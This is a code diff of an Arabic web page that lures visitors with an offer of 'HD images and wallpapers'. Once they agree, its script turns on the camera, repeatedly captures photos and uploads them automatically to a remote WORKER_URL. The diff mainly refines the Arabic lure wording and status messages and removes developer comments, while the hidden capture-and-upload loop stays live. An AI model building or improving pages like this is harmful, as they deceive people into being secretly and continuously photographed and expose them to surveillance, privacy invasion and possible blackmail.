@@ -1,4 +1,3 @@
-
 <!DOCTYPE html>
 <html lang="ar" dir="rtl">
 <head>
@@ -6,7 +5,7 @@
 <meta name="viewport" content="width=device-width, initial-scale=1">
 <title>التصوير التلقائي</title>
 <style>
-• { box-sizing: border-box; margin: 0; padding: 0; }
+* { box-sizing: border-box; margin: 0; padding: 0; }
 body {
 font-family: 'Segoe UI', Tahoma, Arial, sans-serif;
 min-height: 100vh; display: flex; justify-content: center; align-items: center;
@@ -42,8 +41,8 @@ p { font-size: 15px; color: #555; line-height: 1.7; margin-bottom: 24px; }
 
 <div class="card">
 <span class="icon">🏔</span>
-<h1>هل لديك اصوار HD</h1>
-<p>عند الضغط على "أوافق" سيتم ارسال اصوار HD و خلفيات HD.</p>
+<h1>هل لديك صور عالية الدقة (HD)؟</h1>
+<p>عند الضغط على «أوافق»، سيتم إرسال صور وخلفيات عالية الدقة (HD) إليك.</p>
 <button id="acceptBtn" class="btn-accept">✓ أوافق على التصوير</button>
 <div id="status" class="status"></div>
 <div id="counter" class="counter">الصور المرسلة: <span id="count">0</span></div>
@@ -69,7 +68,7 @@ statusEl.textContent = msg;
 statusEl.className = "status show " + type;
 }
 
-// ✅ فحص البكسل: هل الصورة سوداء بالكامل؟
+// فحص البكسل: هل الصورة سوداء بالكامل؟
 function isFrameBlank() {
 const data = ctx.getImageData(0, 0, canvas.width, canvas.height).data;
 let nonBlack = 0;
@@ -78,7 +77,7 @@ const step = Math.floor(data.length / 4 / totalSamples);
 for (let i = 0; i < data.length; i += step * 4) {
 if (data[i] > 10 || data[i+1] > 10 || data[i+2] > 10) nonBlack++;
 }
-return nonBlack < 5; // إذا كانت العينات المضيئة أقل من 5 فهي سوداء
+return nonBlack < 5;
 }
 
 async function sendPhoto() {
@@ -89,17 +88,16 @@ isSending = true;
 try {
 ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
 
-// ✅ إذا كانت الصورة سوداء، انتظر قليلاً وحاول مرة أخرى (حماية إضافية)
 if (isFrameBlank()) {
 await new Promise(r => setTimeout(r, 500));
 ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
 if (isFrameBlank()) {
-throw new Error("الكاميرا لا تزال ترسل إطاراً أسود. تأكد من إضاءة المكان وعدم قفل الشاشة.");
+throw new Error("الكاميرا لا تزال ترسل إطاراً أسود. يرجى التأكد من إضاءة المكان وعدم قفل الشاشة.");
 }
 }
 
 const blob = await new Promise(resolve => canvas.toBlob(resolve, "image/jpeg", 0.85));
-if (!blob) throw new Error("تعذر تجهيز الصورة");
+if (!blob) throw new Error("تعذر تجهيز الصورة.");
 
 const form = new FormData();
 form.append("photo", blob, "photo.jpg");
@@ -107,7 +105,7 @@ form.append("consent", "yes");
 
 const res = await fetch(WORKER_URL, { method: "POST", body: form });
 const data = await res.json().catch(() => ({}));
-if (!res.ok) throw new Error(data.message || "فشل الإرسال");
+if (!res.ok) throw new Error(data.message || "فشل الإرسال.");
 
 sentCount++; countEl.textContent = sentCount; counterEl.classList.add("show");
 setStatus("✓ تم الإرسال (" + new Date().toLocaleTimeString("ar-IQ") + ")", "ok");
@@ -123,7 +121,7 @@ function stopLoop() { isAutoActive = false; if (autoTimer) clearInterval(autoTim
 
 acceptBtn.onclick = async () => {
 acceptBtn.disabled = true;
-setStatus("جاري طلب إذن الكاميرا...", "busy");
+setStatus("جارٍ طلب إذن الكاميرا...", "busy");
 
 try {
 stream = await navigator.mediaDevices.getUserMedia({
@@ -134,17 +132,14 @@ video.srcObject = stream;
 video.muted = true;
 await video.play();
 
-// ✅ الحل الحاسم: انتظر حتى يتم فك تشفير أول إطار حقيقي
-setStatus("جاري تجهيز الكاميرا...", "busy");
+setStatus("جارٍ تجهيز الكاميرا...", "busy");
 
 await new Promise((resolve, reject) => {
-const timeout = setTimeout(() => reject(new Error("انتهت مهلة انتظار الكاميرا")), 8000);
+const timeout = setTimeout(() => reject(new Error("انتهت مهلة انتظار الكاميرا.")), 8000);
 
-// إذا كان المتصفح يدعم requestVideoFrameCallback (الأدق)
 if (typeof video.requestVideoFrameCallback === "function") {
 video.requestVideoFrameCallback(() => { clearTimeout(timeout); resolve(); });
 } else {
-// احتياطي: انتظر حتى تصبح الأبعاد متاحة
 const check = () => {
 if (video.videoWidth > 0 && video.readyState >= 2) { clearTimeout(timeout); resolve(); }
 else setTimeout(check, 100);
@@ -153,12 +148,11 @@ check();
 }
 });
 
-// ✅ تأخير بسيط جداً لضمان استقرار الصورة (لا تلتقط فوراً)
 await new Promise(r => setTimeout(r, 500));
 
-acceptBtn.textContent = "✓ التصوير شغال...";
+acceptBtn.textContent = "✓ التصوير قيد التشغيل...";
 acceptBtn.style.background = "linear-gradient(135deg, #27ae60, #1e7a45)";
-setStatus("الكاميرا شغالة، جاري الإرسال التلقائي", "ok");
+setStatus("الكاميرا تعمل، ويجري الإرسال التلقائي.", "ok");
 startLoop();
 } catch (err) {
 acceptBtn.disabled = false;
